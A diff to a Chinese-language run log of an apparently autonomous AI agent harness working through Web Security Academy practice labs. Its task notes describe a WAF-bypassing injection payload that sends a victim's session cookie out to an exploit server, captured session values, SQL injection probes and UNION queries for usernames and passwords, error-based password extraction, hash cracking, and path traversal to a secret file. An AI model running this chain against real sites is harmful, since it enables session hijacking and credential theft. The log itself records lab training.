@@ -718,3 +718,39 @@ administrator！）。这是 PE2 的正确解法结构，距离落地只差一�
 [11-30 21:39:58] RUN-2 退出码=None 控制台 2370 字符 | 状态: {'todo': [('T1', 'done'), ('T10', 'pending'), ('T11', 'pending'), ('T12', 'pending'), ('T13', 'pending'), ('T14', 'pending'), ('T15', 'done'), ('T2', 'done'), ('T3', 'done'), ('T4', 'done'), ('T5', 'done'), ('T6', 'blocked'), ('T7', 'done'), ('T8', 'done'), ('T9', 'pending')], 'notes': {'T1': '已完成：JSON searchTerm 注入 location 版载荷（WAF 拦 fetch( 字面量）。payload_raw: test"};locati', 'T10': '按 T9 列数构造 UNION SELECT username,password FROM users（表/列名可猜 users/username/passwo', 'T11': 'httpx 两步：GET /Login 取 csrf token 与 cookie → POST /Login（csrf+username=administra', 'T12': 'browser-action use_session=true session_name=admin goto /admin_panel；并用 httpx 带 ', 'T13': '严格按 T12 测绘出的真实端点/参数执行（预览/下载类 path、filename，或删除用户对话框弹文件路径等形态）；逐字记录 secret 原文（大小写/', 'T14': 'httpx POST https://0a13004804da103981a552fe00e600a7.web-security-academy.net/sub', 'T15': '已证伪关闭：id 参数服务端归属校验，非本人一律 302，无 IDOR 无注入。', 'T2': '已完成并回读一致（证据 20261130-200856-exploit-store.txt）。', 'T3': '已完成：根路径 /?find=<payload_enc> 触发 location 重定向，自己 UA 落 /x/session=JcwyJSs4R174B9ZH', 'T4': '已完成：受害者访问 /exploit 外传 cookie，赃物落 /x/session=ihSmN7EaGVeJwfHemlVKojZXSi8TvHO2（勿再重', 'T5': '已完成：carlos session=ihSmN7EaGVeJwfHemlVKojZXSi8TvHO2（正确值，勿多写 i）。', 'T6': '已完成（黑板佐证 /my-account 200 username=carlos）。前次 note 标重派预算耗尽系记录瑕疵，会话导入实已成功（T7/T8 均已', 'T7': '已完成：/admin_panel 401 拒；/filtered_search 200 可达，控件为 Sort by/Order/By author。', 'T8': '（无总结输出） | 写回 findings=+0（探了但零写回）', 'T9': '对 T8 真实参数名逐一 inj-probe 单引号/布尔差分 → sqli-probe 判定；命中后用 UNION SELECT NULL 递增定列数、定位回'}, 'findings': 0, 'activity': 118, 'last_activity': '2026-11-30 21:35:14', 'wedged': False}
 
 [11-30 21:40:01] === 终态: 考试窗口到期 ===
+
+[11-30 22:05:03] === 2h 完整测试：监督循环启动（lab 0ac600c403764731805b440e00c000fa.web-security-academy.net，侦察接力 + 供应商门禁 + 预算无上限）===
+
+[11-30 22:05:08] [gate] 供应商门禁通过
+
+[11-30 22:05:08] === 引擎 RUN-1 发车 ===
+
+[12-02 12:27:48] === 2h 完整测试：监督循环启动（lab 0ab700b403c62d8980dd0327002200d0.web-security-academy.net，侦察接力 + 供应商门禁 + 预算无上限）===
+
+[12-02 12:27:53] [gate] 供应商门禁通过
+
+[12-02 12:27:53] === 引擎 RUN-1 发车 ===
+
+[12-02 12:28:00] 第十八轮复盘入册（主控）：T9 exhausted 的真因不是『filtered_search 不可注入』——证据 20261130-225357-browser-action.txt 显示 5/5 探测（含基线 organize=4&order=Ascending&BlogArtist=Any+author）全部 HTTP 400 'Missing parameter'。根因：表单共 4 字段（find/organize/order/BlogArtist），查询串漏 find 即 400。T9 的重派预算烧在无效基线上。修正已入种子 v8（正确起点：find= 带上先确认 200 基线再注入）。第十九轮发车验证。
+
+[12-02 13:29:58] RUN-1 退出码=2 控制台 19049 字符 | 状态: {'todo': [('T1', 'done'), ('T10', 'pending'), ('T11', 'pending'), ('T12', 'pending'), ('T13', 'pending'), ('T2', 'done'), ('T3', 'done'), ('T4', 'done'), ('T5', 'blocked'), ('T6', 'pending'), ('T7', 'pending'), ('T8', 'pending'), ('T9', 'pending')], 'notes': {'T1': '已完成：location= 外传版载荷绕过首页 WAF，response_file=/exploit 挂载并回读一致。', 'T10': '用注入原语把 admin session 装进浏览器 cookie（同 T5 手法），或 browser-action 设置 cookie；然后 goto /a', 'T11': 'browser-visit /admin_panel 抓全部链接、表单与脚本（如 /admin_panel/delete、用户编辑页、预览/下载入口），逐个跟进', 'T12': '用 T11 黑板记录的请求模板请求 /home/carlos/secret（路径穿越如 ../../home/carlos/secret 视参数而定），确认响应', 'T13': 'httpx POST `https://0ab700b403c62d8980dd0327002200d0.web-security-academy.net/su', 'T2': '已完成：04:48 HeadlessChrome 自访即落 /x/session=y5w6EOM0gepd6XrzBABQs8xcY34Vhb9n，编码含 %2', 'T3': '已完成：exploit-deliver 带与 STORE 完全一致的 body。', 'T4': '已完成：evidence 20261202-130150-exploit-log.txt，唯一真实受害者会话 session=yMqTRSOFWmntCy8Pw', 'T5': 'verify未过: 渲染 Burp Suite Certified Practitioner（7 链接，1 表单/3 输入框，状态 200）{"page": {', 'T6': "第十八轮真因：5/5 探测返 HTTP 400 'Missing parameter' 是因为查询串漏了 find，基线不可注入结论不成立。正确基线：httpx", 'T7': "在 200 基线上逐参探测：① find 字符串型——`find='`、`find='||'1`、`find=' AND 1=1--` 与 `AND 1=2--", 'T8': "按 T7 命中的参数构造 `' UNION SELECT username,password FROM users--`（按报错/回显调列数与列类型对齐，可用 ", 'T9': 'hashcrack 破解 T8 的 bcrypt 哈希（练习场密码短，可秒破）；httpx 两步：GET /Login 取 csrf → POST /Login'}, 'findings': 0, 'activity': 59, 'last_activity': '2026-12-02 13:24:32', 'wedged': False}
+
+[12-02 13:30:01] RUN-1 非终态退出（基础设施性），30s 后重启
+
+[12-02 13:30:36] [gate] 供应商门禁通过
+
+[12-02 13:30:36] === 引擎 RUN-2 发车 ===
+
+[12-02 13:47:05] RUN-2 退出码=2 控制台 9738 字符 | 状态: {'todo': [('T1', 'done'), ('T10', 'pending'), ('T11', 'pending'), ('T12', 'pending'), ('T13', 'pending'), ('T2', 'done'), ('T3', 'done'), ('T4', 'done'), ('T5', 'blocked'), ('T6', 'pending'), ('T7', 'pending'), ('T8', 'pending'), ('T9', 'pending')], 'notes': {'T1': '已完成：location= 外传版载荷绕过首页 WAF，response_file=/exploit 挂载并回读一致。', 'T10': '用注入原语把 admin session 装进浏览器 cookie（同 T5 手法），或 browser-action 设置 cookie；然后 goto /a', 'T11': 'browser-visit /admin_panel 抓全部链接、表单与脚本（如 /admin_panel/delete、用户编辑页、预览/下载入口），逐个跟进', 'T12': '用 T11 黑板记录的请求模板请求 /home/carlos/secret（路径穿越如 ../../home/carlos/secret 视参数而定），确认响应', 'T13': 'httpx POST `https://0ab700b403c62d8980dd0327002200d0.web-security-academy.net/su', 'T2': '已完成：04:48 HeadlessChrome 自访即落 /x/session=y5w6EOM0gepd6XrzBABQs8xcY34Vhb9n，编码含 %2', 'T3': '已完成：exploit-deliver 带与 STORE 完全一致的 body。', 'T4': '已完成：evidence 20261202-130150-exploit-log.txt，唯一真实受害者会话 session=yMqTRSOFWmntCy8Pw', 'T5': 'verify未过: 渲染 Burp Suite Certified Practitioner（7 链接，1 表单/3 输入框，状态 200）{"page": {', 'T6': "第十八轮真因：5/5 探测返 HTTP 400 'Missing parameter' 是因为查询串漏了 find，基线不可注入结论不成立。正确基线：httpx", 'T7': "在 200 基线上逐参探测：① find 字符串型——`find='`、`find='||'1`、`find=' AND 1=1--` 与 `AND 1=2--", 'T8': "按 T7 命中的参数构造 `' UNION SELECT username,password FROM users--`（按报错/回显调列数与列类型对齐，可用 ", 'T9': 'hashcrack 破解 T8 的 bcrypt 哈希（练习场密码短，可秒破）；httpx 两步：GET /Login 取 csrf → POST /Login'}, 'findings': 0, 'activity': 59, 'last_activity': '2026-12-02 13:24:32', 'wedged': False}
+
+[12-02 13:47:07] RUN-2 非终态退出（基础设施性），30s 后重启
+
+[12-02 13:47:39] [gate] 供应商门禁通过
+
+[12-02 13:47:39] === 引擎 RUN-3 发车 ===
+
+[12-02 14:26:21] 窗口到期，终止引擎进程
+
+[12-02 14:26:23] RUN-3 退出码=None 控制台 12330 字符 | 状态: {'todo': [('T1', 'done'), ('T10', 'pending'), ('T11', 'pending'), ('T12', 'pending'), ('T13', 'pending'), ('T2', 'done'), ('T3', 'done'), ('T4', 'done'), ('T5', 'blocked'), ('T6', 'done'), ('T7', 'done'), ('T8', 'done'), ('T9', 'pending')], 'notes': {'T1': '已完成：location= 外传版载荷绕过首页 WAF，response_file=/exploit 挂载并回读一致。', 'T10': 'T9 已把 admin 会话存为具名会话 admin，无需再注入导入——直接 browser-visit /admin_panel，use_session=tr', 'T11': 'browser-visit /admin_panel（具名 admin）抓全部链接、表单与脚本（如 /admin_panel/delete、用户编辑、预览/下载', 'T12': '用 T11 黑板模板请求 /home/carlos/secret（直读或按参数形态穿越 ../../home/carlos/secret）；确认响应体是文件内容', 'T13': 'httpx POST https://0ab700b403c62d8980dd0327002200d0.web-security-academy.net/sub', 'T2': '已完成：04:48 HeadlessChrome 自访即落 /x/session=y5w6EOM0gepd6XrzBABQs8xcY34Vhb9n，编码含 %2', 'T3': '已完成：exploit-deliver 带与 STORE 完全一致的 body。', 'T4': '已完成：evidence 20261202-130150-exploit-log.txt，唯一真实受害者会话 session=yMqTRSOFWmntCy8Pw', 'T5': '[blocked/verify_failed] 重派预算耗尽——永久结案。Stage 1 目标实际已由后续 browser-action 路线达成并落证（bla', 'T6': '已完成（2026-12-02 05:23，evidence 20261202-132030/131945-browser-action.txt）：正确基线 fi', 'T7': '已完成：错误回显 CAST 反射一次性命中——GET /filtered_search?find=&organize=4&order=ASC,(SELECT+C', 'T8': '结案（分支未触发）：T7 反射提取已得明文密码，非 bcrypt 哈希，UNION/hashcrack 前置条件（回显拿不到值）不成立，无需执行。', 'T9': '已完成（2026-12-02 05:15，evidence 20261202-141530-browser-action.txt）：POST /login（cs'}, 'findings': 0, 'activity': 85, 'last_activity': '2026-12-02 14:23:46', 'wedged': False}
+
+[12-02 14:26:25] === 终态: 考试窗口到期 ===
